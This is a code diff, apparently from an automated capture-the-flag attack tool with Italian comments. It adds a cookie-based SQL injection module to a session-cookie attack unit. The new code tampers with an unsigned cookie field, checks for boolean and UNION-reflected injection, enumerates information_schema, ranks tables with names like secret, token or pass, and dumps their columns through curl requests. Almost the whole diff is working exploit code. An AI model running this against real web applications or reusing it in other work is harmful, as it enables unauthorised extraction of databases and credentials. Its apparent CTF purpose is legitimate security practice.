@@ -83,6 +83,33 @@ def _target_cookie(jar: dict[str, str]) -> tuple[str, Token] | None:
     return fallback
 
 
+# Marker per la SQLi riflessa: uno per contare le colonne, due per delimitare il
+# dato estratto nell'HTML (così lo si isola in modo deterministico).
+_MARKER = "l4mpomark3r"
+_PRE, _POST = "zzLAMPzz", "zzPMALzz"
+_FLAGGY = ("flag", "secret", "ctf", "key", "token", "pass")
+
+
+def _norm(text: str) -> str:
+    return " ".join((text or "").split())
+
+
+def _between(text: str, pre: str, post: str) -> str:
+    i = (text or "").find(pre)
+    if i == -1:
+        return ""
+    j = text.find(post, i + len(pre))
+    return text[i + len(pre):j] if j != -1 else ""
+
+
+def _reflected_list(text: str) -> list[str]:
+    return [x for x in _between(text, _PRE, _POST).split(",") if x]
+
+
+def _rank_flaggy(tables: list[str]) -> list[str]:
+    return sorted(tables, key=lambda t: 0 if any(k in t.lower() for k in _FLAGGY) else 1)
+
+
 @register
 class CookieAttackUnit(BaseUnit):
     """Attacco ai cookie di sessione: token non firmato → tampering ID + SQLi."""
@@ -177,6 +204,79 @@ class CookieAttackUnit(BaseUnit):
                     return got
         return []
 
+    async def _inject(self, ctx, jar, name, tok, field, payload, endpoint):
+        """Inietta `payload` nel campo del cookie, scarica l'endpoint, ritorna
+        (stdout, cmd) oppure None se curl è assente."""
+        j = dict(jar)
+        j[name] = encode_token(set_field(tok, field, payload))
+        cmd = ["curl", "-s", "-i", endpoint, "--cookie", _cookie_header(j),
+               *proxy_args("curl", ctx.config.proxy)]
+        res = await ctx.runner.run(cmd, timeout=60)
+        return None if res.missing else (res.stdout, cmd)
+
+    async def _sqli(self, ctx, jar, name, tok, endpoint) -> list[Finding]:
+        """SQLi nel valore del cookie: conferma boolean, trova le colonne con una
+        UNION riflessa, poi enumera `information_schema` e fa il dump; i flag sono
+        validati da harvest_flags. Payload fissi (deterministico, non distruttivo)."""
+        findings: list[Finding] = []
+        for field in int_fields(tok.obj):
+            cur = tok.obj[field]
+            rt = await self._inject(ctx, jar, name, tok, field, f"{cur} AND 1=1", endpoint)
+            rf = await self._inject(ctx, jar, name, tok, field, f"{cur} AND 1=2", endpoint)
+            if rt is None or rf is None:
+                return findings
+            boolean_diff = _norm(rt[0]) != _norm(rf[0])
+
+            cols = 0
+            for n in range(1, 7):
+                sel = ",".join(f"'{_MARKER}'" if i == 0 else "NULL" for i in range(n))
+                r = await self._inject(ctx, jar, name, tok, field, f"-1 UNION SELECT {sel}", endpoint)
+                if r is None:
+                    return findings
+                if _MARKER in r[0]:
+                    cols = n
+                    break
+            if not cols and not boolean_diff:
+                continue
+
+            findings.append(Finding(
+                value=f"SQLi nel cookie non firmato: campo {field} del cookie {name} iniettabile",
+                category="meta", tool="cookie", command="", output_ref=None,
+                rationale="il valore del cookie finisce in una query SQL senza sanitizzazione",
+                source="META", ts=time.time(),
+            ))
+            if not cols:
+                continue  # iniettabile ma non riflessa: niente estrazione UNION in v1
+
+            def union(expr: str, frm: str = "") -> str:
+                parts = [expr if i == 0 else "NULL" for i in range(cols)]
+                q = f"-1 UNION SELECT {','.join(parts)}"
+                return q + (f" FROM {frm}" if frm else "")
+
+            wrap = f"concat('{_PRE}',{{}},'{_POST}')"
+            rtabs = await self._inject(ctx, jar, name, tok, field, union(
+                wrap.format("group_concat(table_name)"),
+                "information_schema.tables WHERE table_schema=database()"), endpoint)
+            if rtabs is None:
+                return findings
+            for table in _rank_flaggy(_reflected_list(rtabs[0])):
+                rcols = await self._inject(ctx, jar, name, tok, field, union(
+                    wrap.format("group_concat(column_name)"),
+                    f"information_schema.columns WHERE table_name='{table}'"), endpoint)
+                if rcols is None:
+                    return findings
+                col_names = _reflected_list(rcols[0])
+                if not col_names:
+                    continue
+                dump = "group_concat(" + ",0x3a,".join(col_names) + ")"
+                rd = await self._inject(ctx, jar, name, tok, field, union(dump, table), endpoint)
+                if rd is None:
+                    return findings
+                got = harvest_flags(ctx, rd[0], "cookie", rd[1])
+                if got:
+                    return findings + got
+        return findings
+
     async def run(self, ctx) -> list[Finding]:
         sess = await self._acquire_session(ctx)
         if sess is None:
@@ -207,5 +307,5 @@ class CookieAttackUnit(BaseUnit):
             findings += flags
             if any(f.category == "flag" for f in flags):
                 return findings
-            # Attacco 2 (Task 4): SQLi nel cookie viene agganciato qui.
+            findings += await self._sqli(ctx, jar, name, tok, endpoint)
         return findings
